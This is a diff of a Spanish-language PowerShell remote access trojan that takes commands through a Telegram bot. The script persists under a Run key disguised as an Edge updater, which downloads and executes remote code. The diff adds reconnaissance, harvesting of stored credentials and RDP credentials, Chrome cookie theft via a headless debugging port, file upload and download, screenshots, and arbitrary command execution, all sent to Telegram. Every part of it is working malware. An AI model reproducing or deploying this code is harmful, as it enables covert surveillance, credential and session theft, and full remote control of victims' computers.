@@ -7,9 +7,50 @@ $U='https://raw.githubusercontent.com/leorik13-booba/static/main/checkon4.txt'
 $mx=New-Object Threading.Mutex($false,'TgB1');if(-not $mx.WaitOne(0)){exit}
 $d="$env:LOCALAPPDATA\Microsoft\EdgeUpdate";New-Item -ItemType Directory -Force $d|Out-Null
 $o="$d\off";$off=if(Test-Path $o){[int](Get-Content $o)}else{0}
+$ivf="$d\iv";$iv=if(Test-Path $ivf){[int](Get-Content $ivf)}else{40}
+$cw=$env:USERPROFILE
 try{New-ItemProperty 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run' -Name 'EdgeUpd' -PropertyType String -Force -Value ('conhost.exe --headless -- powershell -w h -nop -c "iex(iwr '''+$U+''' -UseBasicParsing).Content"')|Out-Null}catch{}
 function T($x){$i=0;while($i -lt $x.Length){&$CU -s --max-time 60 --data-urlencode "chat_id=$c" --data-urlencode "text=$($x.Substring($i,[Math]::Min(3500,$x.Length-$i)))" "$TG$tk/sendMessage"|Out-Null;$i+=3500;Start-Sleep -m 400}}
 function G($p){&$CU -s --max-time 120 -F "chat_id=$c" -F "document=@$p" "$TG$tk/sendDocument"|Out-Null}
+function ID{"admin=$([Security.Principal.WindowsPrincipal][Security.Principal.WindowsIdentity]::GetCurrent()).IsInRole('Administrators') sesion=$((Get-Process -Id $PID).SessionId) iv=$iv cwd=$cw"}
+function DR($p){$p=[Environment]::ExpandEnvironmentVariables($p);if(-not(Test-Path $p)){return "no existe: $p"};(Get-ChildItem $p -Force -EA 0|%{"$($_.Mode) $($_.Length) $($_.Name)"}) -join "`n"}
+function GET1($p){$p=[Environment]::ExpandEnvironmentVariables($p);if(-not(Test-Path $p)){return "no existe: $p"}
+ if((Get-Item $p).PSIsContainer){$z="$d\z.zip";Compress-Archive "$p\*" $z -Force;$p=$z}
+ if((Get-Item $p).Length -gt 49MB){return "pesa $([int]((Get-Item $p).Length/1MB))MB, usa dr y baja por partes"}
+ G $p;Remove-Item "$d\z.zip" -Force -EA 0;'ok'}
+function REC{$a=@("host=$env:COMPUTERNAME user=$env:USERNAME dom=$env:USERDOMAIN"
+ 'software:';((Get-ItemProperty HKLM:\Software\Microsoft\Windows\CurrentVersion\Uninstall\*,HKLM:\Software\Wow6432Node\Microsoft\Windows\CurrentVersion\Uninstall\*).DisplayName|?{$_}) -join '; '
+ 'ventanas:';(Get-Process|?{$_.MainWindowTitle}|%{"$($_.Name) | $($_.MainWindowTitle)"}) -join '; '
+ 'unidades:';net use 2>&1|Out-String
+ 'arp:';arp -a 2>&1|Out-String
+ 'raiz C:';(Get-ChildItem C:\ -Directory -EA 0|select -Expand Name) -join ' ')
+ $f="$d\r.txt";$a -join "`n"|Set-Content $f -Encoding utf8;G $f;Remove-Item $f -Force;'recon ok'}
+function CR{$a=@('cmdkey:';cmdkey /list 2>&1|Out-String
+ 'net use:';net use 2>&1|Out-String
+ 'rdp:';((Get-ChildItem $env:USERPROFILE,C:\Users\Public -Filter *.rdp -Recurse -Depth 4 -EA 0|%{"$($_.FullName): "+(gc $_.FullName|select-string 'full address|username')}) -join "`n")
+ 'winlogon:';reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" 2>&1|Out-String
+ 'history:';(Get-Content "$env:APPDATA\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt" -EA 0|Out-String))
+ $f="$d\c.txt";$a -join "`n"|Set-Content $f -Encoding utf8;G $f;Remove-Item $f -Force;'creds ok'}
+function CK{$s="$env:LOCALAPPDATA\Google\Chrome\User Data";if(-not(Test-Path $s)){return 'sin perfil chrome'}
+ $tp="$d\p$(Get-Random)";New-Item -ItemType Directory -Force "$tp\Default\Network"|Out-Null
+ Copy-Item "$s\Local State" $tp -Force -EA 0;Copy-Item "$s\Default\Network\Cookies" "$tp\Default\Network" -Force -EA 0
+ $ch=@("$env:ProgramFiles\Google\Chrome\Application\chrome.exe","${env:ProgramFiles(x86)}\Google\Chrome\Application\chrome.exe")|?{Test-Path $_}|Select -First 1
+ if(-not $ch){return 'sin chrome'}
+ Start-Process $ch -WindowStyle Hidden -ArgumentList "--headless=new","--remote-debugging-port=9333","--user-data-dir=$tp","--no-first-run","about:blank";Start-Sleep 8
+ $w=(irm "http://127.0.0.1:9333/json"|?{$_.type -eq 'page'})[0].webSocketDebuggerUrl
+ if(-not $w){return 'no abrio el puerto'}
+ $cl=New-Object System.Net.WebSockets.ClientWebSocket;$ct=[Threading.CancellationToken]::None
+ $cl.ConnectAsync([Uri]$w,$ct).Wait()
+ $b=[Text.Encoding]::UTF8.GetBytes('{"id":2,"method":"Network.getAllCookies"}')
+ $cl.SendAsync((New-Object ArraySegment[byte] -ArgumentList @(,$b)),[System.Net.WebSockets.WebSocketMessageType]::Text,$true,$ct).Wait()
+ $rb=New-Object byte[] 16777216;$js=''
+ for($i=0;$i -lt 20;$i++){$r=$cl.ReceiveAsync((New-Object ArraySegment[byte] -ArgumentList @(,$rb)),$ct).Result;$js+=[Text.Encoding]::UTF8.GetString($rb,0,$r.Count);if($js -match '"id":2'){break}}
+ $cl.Dispose();Get-Process chrome|?{$_.StartTime -gt (Get-Date).AddMinutes(-2)}|Stop-Process -Force -EA 0
+ $f="$d\k.json";(($js|ConvertFrom-Json).result.cookies|%{@{domain=$_.domain;name=$_.name;value=$_.value;path=$_.path;expirationDate=$_.expires;secure=$_.secure;httpOnly=$_.httpOnly}})|ConvertTo-Json|Out-File $f
+ Remove-Item $tp -Recurse -Force -EA 0;G $f;Remove-Item $f -Force;"$((($js|ConvertFrom-Json).result.cookies).Count) cookies"}
+function SD($n){$n|Set-Content $ivf;"intervalo $n"}
+function RMX{Remove-ItemProperty 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run' -Name 'EdgeUpd' -EA 0;'persistencia fuera'}
+function NOTE($t){$t|Set-Content "$d\n.txt" -Encoding utf8;'nota guardada'}
 Start-Sleep (Get-Random -Max $JM)
 T "vivo: $env:COMPUTERNAME / $env:USERNAME / $(Get-Date -f 's')"
 while($true){
@@ -19,12 +60,21 @@ $off=$u.update_id+1;$off|Set-Content $o
 if("$($u.message.chat.id)" -ne "$c"){continue}
 $x=$u.message.text;if(-not $x){continue}
 if($x -eq 'die'){T 'chau';Remove-ItemProperty 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run' -Name EdgeUpd -EA 0;exit}
-if($x.StartsWith('get ')){G ($x.Substring(4) -replace '"','');continue}
-if($x.StartsWith('ss ')){try{Add-Type -AssemblyName System.Windows.Forms,System.Drawing;$b=[Windows.Forms.SystemInformation]::VirtualScreen;$g=New-Object Drawing.Bitmap $b.Width,$b.Height;[Drawing.Graphics]::FromImage($g).CopyFromScreen($b.Left,$b.Top,0,0,$g.Size);$p="$d\s.jpg";$g.Save($p,[Drawing.Imaging.ImageFormat]::Jpeg);$g.Dispose();G $p;Remove-Item $p -Force}catch{T "ERR $"};continue}
-$y=try{(Invoke-Expression $x 2>&1|Out-String)}catch{$.Exception.Message}
+if($x -eq 'id'){T (ID);continue}
+if($x -eq 'rec'){T (REC);continue}
+if($x -eq 'cr'){T (CR);continue}
+if($x -eq 'ck'){T (CK);continue}
+if($x -eq 'rmx'){T (RMX);continue}
+if($x.StartsWith('get ')){T (GET1 $x.Substring(4));continue}
+if($x.StartsWith('dr ')){T (DR $x.Substring(3));continue}
+if($x.StartsWith('cd ')){$p=[Environment]::ExpandEnvironmentVariables($x.Substring(3));if(Test-Path $p){$cw=$p;T "cwd=$cw"}else{T "no existe: $p"};continue}
+if($x.StartsWith('note ')){T (NOTE $x.Substring(5));continue}
+if($x.StartsWith('sd ')){T (SD $x.Substring(3));continue}
+if($x.StartsWith('dl ')){$p=$x.Substring(3).Split(' ',2);if($p.Count -lt 2){T 'uso: dl <url> <destino>';continue};&$CU -s -o ([Environment]::ExpandEnvironmentVariables($p[1])) $p[0];T "bajado $($p[1])";continue}
+if($x.StartsWith('ss ')){try{Add-Type -AssemblyName System.Windows.Forms,System.Drawing;$b=[Windows.Forms.SystemInformation]::VirtualScreen;$g=New-Object Drawing.Bitmap $b.Width,$b.Height;[Drawing.Graphics]::FromImage($g).CopyFromScreen($b.Left,$b.Top,0,0,$g.Size);$p="$d\s.jpg";$g.Save($p,[Drawing.Imaging.ImageFormat]::Jpeg);$g.Dispose();G $p;Remove-Item $p -Force}catch{T "ERR $_"};continue}
+$y=try{(Invoke-Expression $x 2>&1|Out-String)}catch{$_.Exception.Message}
 if(-not $y){$y='(sin salida)'}
 T $y
 }
 Start-Sleep (Get-Random -Min 25 -Max 70)
-Start-Sleep (Get-Random -Min $iv -Max ($iv+30))
 }
